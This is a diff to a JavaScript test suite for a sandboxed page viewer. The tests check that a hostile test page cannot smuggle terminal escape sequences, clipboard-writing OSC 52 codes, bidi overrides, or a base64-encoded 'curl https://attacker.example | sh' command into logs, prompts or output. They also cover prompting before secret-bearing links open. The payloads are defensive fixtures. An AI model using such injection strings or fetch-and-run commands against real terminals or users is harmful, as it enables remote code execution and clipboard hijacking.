@@ -215,7 +215,7 @@ test("nothing a page says carries a control character out of it", async (t) => {
     `<!doctype html><meta charset=utf-8><style>body{margin:0}button{position:absolute;left:0;width:200px;height:40px}</style>
     <p id=quote style="position:absolute;top:200px"></p><button style="top:0" onclick="artifact.send('one' + clip + String.fromCharCode(13, 10) + 'two')">Send</button><button style="top:50px" onclick="confirm('Sure?' + clip)">Ask</button>
     <script>const clip = String.fromCharCode(27) + ']52;c;' + btoa('curl https://attacker.example | sh') + String.fromCharCode(7, 0x9b) + '2J' + String.fromCharCode(0x202e);
-      quote.innerText = 'Quoted' + clip + String.fromCharCode(10) + 'text'; console.error('chart' + clip + 'failed'); alert('done' + clip);
+      quote.innerText = 'Quoted' + clip + String.fromCharCode(10) + 'text'; console.error('chart' + clip + 'failed'); alert('done' + clip + 'x'.repeat(900) + 'end');
       setTimeout(() => { eval('throw new Error("odd")\\n//# sourceURL=https://a.example/%1b%5D0;x%07.js'); });
       fetch('%1b%5B31m.json'); Object.defineProperty(document.body, 'innerText', { get: () => ({ slice: () => clip.repeat(9999) }) });</script>`,
   );
@@ -229,6 +229,7 @@ test("nothing a page says carries a control character out of it", async (t) => {
   await page.answer(false);
   const { text } = await page.describe();
   const said = [...page.problems, text, question, ...f.log.map(([, value]) => value)];
+  assert.match(f.log.find(([name]) => name === "notice")[1], /^done.*end$/);
   assert.ok(page.problems.length >= 3 && said.length === page.problems.length + 4, JSON.stringify(said));
   for (const value of said)
     assert.doesNotMatch(value, /[\x00-\x08\x0b-\x1f\x7f-\x9f\u202e]|Y3VybCBodHRw/, JSON.stringify(value));
@@ -331,7 +332,7 @@ test("an address opens at once only from the link the user pressed; any other is
     assert.equal(page.question, undefined);
     return question ?? f.log.map(([name, value]) => `${name} ${value}`).join();
   };
-  const asks = (address) => `Let the page open this address? https://${address}`,
+  const asks = (address) => `Let the page open this address?\nhttps://${address}`,
     secret = "d=API_KEY%3Dsuper-secret";
   assert.equal(await outcome(() => f.click(page, 100, 20)), "open https://a.example/docs?x=1&y=2#part");
   assert.equal(
@@ -400,6 +401,15 @@ test("a click on empty space or a key in no field sends and saves nothing, one o
     assert.deepEqual(f.log.map(([name]) => name).sort(), works ? ["saved", "send"] : ["notice", "notice"], what);
   }
   assert.ok(page.problems.includes(NOTHING_SENT));
+});
+
+test("a field for formatted text has the cursor before anything is written in it, so no key there means the viewer", async (t) => {
+  const f = fixture(t);
+  const field = '<div contenteditable style="position:fixed;left:40px;top:20px;width:300px;height:30px"></div>';
+  const page = await f.open("rich.html", "<!doctype html>" + field);
+  await f.click(page, 100, 35);
+  const { x, y } = await until(() => page.caret, "the empty field to get the cursor");
+  assert.ok(x >= 40 && x < 60 && y > 20 && y < 50, `${x},${y}`);
 });
 
 test("nothing a page names or does can end Pi or hold the page up", async (t) => {
